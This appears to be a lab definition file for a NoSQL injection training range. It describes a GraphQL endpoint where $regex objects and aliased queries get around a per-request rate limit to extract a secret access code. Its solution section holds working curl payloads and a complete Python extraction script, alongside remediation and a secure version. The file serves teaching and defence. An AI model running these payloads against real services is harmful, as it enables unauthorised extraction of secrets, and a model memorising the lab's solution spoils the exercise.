@@ -1,0 +1,109 @@
+# GQL-03: Thirty guesses, one request. Lab data for the NoSQLi Range academy.
+id: GQL-03
+order: 42
+title: Thirty guesses, one request
+category: graphql-api
+technique: boolean
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql (introspection on; the mobile app uses /graphql/app)
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-799
+summary: 'priceListAccess(code: JSON!) answers valid: true or false for a $regex object, and its allowance of 10 checks a minute counts
+  HTTP requests, so 32 aliases in one request test a whole alphabet at once.'
+scenario: Trade customers unlock the trade price list with an access code (TPL- and six characters from ABCDEFGHJKLMNPQRSTUVWXYZ23456789).
+  The check allows 10 a minute.
+objective: Recover the current trade price list code and have the check confirm it.
+application:
+  feature: 'Marketplace API: Query.priceListAccess'
+  route: POST /graphql
+  vulnerable_parameter: code (JSON scalar)
+  other_parameters:
+  - aliases of the field
+  query_context: 'Filter value of code in findOne({ code, active: true }); the allowance counts requests, not checks'
+  start: /marketplace
+query:
+  vulnerable: 'db.price_lists.findOne({ code: { $regex: "^TPL-K" }, active: true })   // x32 aliases, one request'
+  secure: 'db.price_lists.findOne({ code: { $eq: "TPL-K7QM2X" }, active: true })   // each check counts'
+learning_objectives:
+- Use GraphQL aliases to ask many questions in one request.
+- Extract a secret through a Boolean answer.
+prerequisites:
+- BOOL-01 helps.
+- Python 3 with requests for the extraction script.
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: these queries need no account'
+completion:
+  rule: target_documents_returned
+  condition: The price list check confirmed the exact current code.
+  evidence: The shop reports the price list's id only when the exact code was sent; the validator compares it with the current list.
+reset:
+  procedure: Rebuilds nm2_lab_gql03 with a new random price list code. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql.js (region NM2:GQL-03 secure, priceListAccess)
+  summary: Every check counts against the allowance, aliases and batched operations included; the code must be a string of the documented
+    shape, compared with $eq.
+code:
+  region: NM2:GQL-03
+  vulnerable: services/shop/src/vulnerable/gql03-price-list.js
+  secure: services/shop/src/features/graphql.js
+source_to_sink:
+- 'Source: the code argument of each priceListAccess alias (JSON scalar).'
+- 'Sink: db.price_lists.findOne({ code, active: true }).'
+- 'Observed: valid true or false per alias.'
+root_cause: The code is used as a query value without a type check, and the rate limit counts HTTP requests although one request can
+  hold many checks.
+remediation:
+- Compare codes with $eq after checking they are strings of the documented shape.
+- Count every field resolution against the allowance (or limit aliases and query cost).
+hints:
+- 'code is a JSON scalar. What does {"$regex": "^TPL-"} answer?'
+- Ten checks a minute is not enough. Can one request hold more than one check?
+- 'GraphQL aliases: c0: priceListAccess(…) c1: priceListAccess(…) … in one query.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser''s developer tools into a shell variable:'
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'One check with a regular expression (true means the code starts with TPL-):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "query($c: JSON!) { priceListAccess(code: $c) { valid } }", "variables": {"c": {"$regex": "^TPL-"}}}
+      JSON
+  - text: 'Two aliases in one request, two answers:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "query($a: JSON!, $b: JSON!) { a: priceListAccess(code: $a) { valid } b: priceListAccess(code: $b) { valid } }", "variables": {"a": {"$regex": "^TPL-A"}, "b": {"$regex": "^TPL-B"}}}
+      JSON
+  - text: 'Test the whole alphabet for each position in one request (32 aliases), six requests in all, then confirm:'
+    code: |-
+      import re, requests
+      URL = "http://127.0.0.1:8680/graphql"
+      H = {"Cookie": "<paste $C>"}
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")
+
+      def ask(prefixes):  # one request: one aliased priceListAccess per prefix
+          decl = ", ".join("$c%d: JSON!" % i for i in range(len(prefixes)))
+          body = " ".join("c%d: priceListAccess(code: $c%d) { valid }" % (i, i) for i in range(len(prefixes)))
+          variables = {"c%d" % i: {"$regex": "^" + re.escape(p)} for i, p in enumerate(prefixes)}
+          data = requests.post(URL, headers=H, json={"query": "query(%s) { %s }" % (decl, body), "variables": variables}).json()["data"]
+          return [data["c%d" % i]["valid"] for i in range(len(prefixes))]
+
+      code = "TPL-"
+      for _ in range(6):
+          code += [c for c, ok in zip(A, ask([code + c for c in A])) if ok][0]
+      print(code, requests.post(URL, headers=H, json={"query": "query($c: JSON!) { priceListAccess(code: $c) { valid name discountPct } }",
+                                                      "variables": {"c": code}}).json())
+  - text: 'The last check returns valid: true with the list''s name and discount, and the lab is solved. In the secure build the $regex
+      check answers false and each alias counts against the 10 a minute.'
+database_notes: One request with 32 aliases settles one character; the six characters take six requests, within the allowance.
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-03-vulnerable]
